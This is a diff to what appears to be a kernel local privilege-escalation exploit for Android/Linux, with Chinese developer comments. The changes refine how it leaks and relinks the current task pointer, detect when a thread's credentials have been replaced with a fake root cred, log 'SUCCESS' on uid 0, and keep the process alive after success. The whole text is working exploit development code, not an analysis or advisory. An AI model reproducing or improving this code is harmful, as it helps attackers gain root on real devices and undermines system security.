@@ -1173,7 +1173,8 @@ static int leak_current_v4(void)
       if (pthread_create(&_th, 0, gu_thread, 0) == 0) {
           int _w; for (_w = 0; _w < 200 && !g_gu_tid; _w++) usleep(1000);
           n = collect_tid((pid_t)g_gu_tid, rs, N, 3000);   /* ★A571: 拉长采样窗 */
-          g_gu_stop = 1; pthread_join(_th, 0);
+          if (getenv("G12_GU_KEEP")) { mark("gu-keep: verifier thread stays alive"); }
+          else { g_gu_stop = 1; pthread_join(_th, 0); }
       } else n = collect(rs, N, 4);
     } else n = collect(rs, N, 4);        /* mode 4 = getuid loop */
     for (i = 0; i < n; i++) {
@@ -1348,7 +1349,13 @@ static void *gu_thread(void *a)
           _k = (int)((_x >> 16) & 0x3f);      /* ★A571: 0..63 次空转打散采样相位 */
           for (_i = 0; _i < _k; _i++) _junk += _i;
           (void)_junk;
-          (void)syscall(SYS_getuid);
+          { int _gu = (int)syscall(SYS_getuid);
+            /* ★A652: 若本线程的 task->cred 被换成假 cred（uid=0），这里立刻就能看到。
+             * 只在 G12_GU_KEEP 打开时启用，并冻结以免后续 syscall 再触发别的问题。*/
+            if (_gu == 0 && getenv("G12_GU_KEEP")) {
+                mark("gu-HIT uid=0 (this thread's cred was replaced)");
+                for (;;) { long _k; for (_k = 0; _k < 2000000; _k++) __asm__ __volatile__("yield" ::: "memory"); }
+            } }
       } }
     return 0;
 }
@@ -3495,6 +3502,17 @@ static void *w_thr(void *a)
         if (!ok) ok = leak_current();
         { char _m[128]; snprintf(_m, sizeof _m, "w-leak(late) ok=%d gcur=%llx", ok,
             (unsigned long long)g_cur); mark(_m); }
+        /* ★A652b: 定向采样（G12_GU_SAMPLE）得到的就是**本进程 gu 线程**的 task，
+         * 必须在这里回写 g_task —— main 早在 4409 行就定过 g_task 了，之后没人再更新，
+         * 这正是"写入落到别的 task"的根因。*/
+        /* ★A656: 不再要求 ok==1 —— g_cur 来自整进程 perf 采样（pid=0），
+         * 非零就一定是本进程某个线程的 task（他进程指针不会恰好通过筛选）。
+         * 之前的 ok 门槛让 g_task 一直停在来历不明的回退值上，这就是"总打到别人"的直接原因。*/
+        if (g_cur && getenv("G12_TASK_FROM_CUR")) {
+            g_task = g_cur;
+            { char _m2[128]; snprintf(_m2, sizeof _m2, "gtask-relink gtask=%llx (from W leak)",
+                (unsigned long long)g_task); mark(_m2); }
+        }
     }
     if (getenv("G12_PRE_STAMP_MARK")) mark("w-pre-stamp");   /* ★A556: 默认关闭——它会改变喷涂前的栈/syscall 序列 */
     stamp_waiter();
@@ -3504,6 +3522,9 @@ static void *w_thr(void *a)
             while (!g_verify_go) __asm__ __volatile__("yield" ::: "memory");
             { int _uf = (int)syscall(SYS_getuid);
               if (g_ev) { g_ev[4] = 0x47530000u | ((unsigned)_uf & 0xffffu); g_ev[5] = 0x57565756u; __sync_synchronize(); }
+              /* ★A653: 无条件打印 W 线程自己的 uid —— 以前只在 uid!=0 时打印，
+               * 于是"W 的 cred 被换掉（uid=0）"这种情况永远看不到日志，是一个致命的观测盲区。*/
+              { char _ba[96]; snprintf(_ba, sizeof _ba, "w-uid=%d %s", _uf, _uf == 0 ? "SUCCESS" : ""); mark(_ba); }
               if (_uf != 0) { char _bf[96]; snprintf(_bf, sizeof _bf, "w-verify getuid=%d (0=SUCCESS)", _uf); mark(_bf); }
               if (_uf == 2000) {   /* ★A595: 只有 uid 未变时才允许 open/read（假 cred 下会崩在 SELinux） */
             char _pf[64], _bb[256]; int _fd, _n2;
@@ -4069,11 +4090,13 @@ static int run_stage(uint64_t pc, uint64_t right)
                 else mark("maincomm-read-fail");
             }
             { int _n5, _hit = -1, _first = -1;
-              for (_n5 = 0; _n5 < 4000; _n5++) {
+              /* ★A662: 取证循环可拉长（G12_FV_LONG）—— 落地后进程需要活着，外部扫描才读得到 comm */
+              { int _lim = getenv("G12_FV_LONG") ? 400000000 : 4000;
+              for (_n5 = 0; _n5 < _lim; _n5++) {
                   int _u = (int)syscall(SYS_getuid);
                   if (_first < 0) _first = _u;
                   if (_u == 0) { _hit = _n5; break; }
-              }
+              } }
               { char _b5[112];
                 if (_hit >= 0) snprintf(_b5, sizeof _b5, "fv-HIT getuid=0 at iter=%d", _hit);
                 else snprintf(_b5, sizeof _b5, "fv-done first=%d iters=%d nohit", _first, _n5);
